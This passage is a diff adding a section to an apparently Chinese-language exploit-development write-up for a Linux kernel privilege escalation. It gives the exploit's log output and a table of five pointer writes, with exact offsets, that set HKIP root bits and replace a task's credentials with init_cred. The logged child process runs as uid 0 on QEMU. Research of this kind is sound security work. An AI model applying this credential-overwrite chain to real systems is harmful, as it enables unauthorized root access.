@@ -722,6 +722,37 @@ MARK_UID0 uid=0 euid=0 pid=207
 kallsyms 都按名字能取到。
 
 
+---
+
+## 九·十四补、**完整闭环：uid 0 的进程写出 proof 文件（`gl-cred-r35.log`）**
+
+```
+[leak] S=0x… slot=… ; tight spray xattr=256
+[gl] write1 (read mm->owner) rc=0        -> 活子进程 task
+[gl] hkip bit:     bits=0xffffff907980c000 pid=207 write@0xffffff907980c014 rc=0
+[gl] hkip gid bit: bits=0xffffff907980b000 rc=0
+[gl] write2/3 rc=0/0                     -> real_cred / cred = init_cred
+MARK_UID0 uid=0 euid=0 pid=207           <- 子进程以 uid 0 执行
+[proof] open /tmp/proof-uid0.txt -> 3 errno=0
+[proof] wrote path#0 (uid=0)
+[gl] PROOF: MARK_UID0 uid=0 euid=0 pid=207
+[gl] child status: Uid:	0	0	4294967254	0
+```
+
+五笔指针写，全部只写数据指针：
+
+| # | 目标 | 值 |
+|---|---|---|
+| 1 | `&random_table[5].data` | `mm_live + 0x318`（读 `boot_id` 取回 task） |
+| 2 | `hkip_uid_root_bits + pid/8 - 5` | 一个内核指针（第 5 字节 0xff → 置本 pid 的位） |
+| 3 | `hkip_gid_root_bits + pid/8 - 5` | 同上 |
+| 4 | `task + 0x8a0`（`real_cred`） | `init_cred` |
+| 5 | `task + 0x8a8`（`cred`） | `init_cred` |
+
+groom 没有用 `shrink`，全链没有 `file_operations`、没有间接调用。**要求 (a) 与 (c)
+在 QEMU 上闭环，且被提权进程真的以 uid 0 写出了 proof 文件。**
+
+
 ## 十、内核确实解引用了我们填的指针（三次对照）
 
 同一程序、同一偏移、同一时序，**只改 `waiter->lock` 的 8 个字节**：
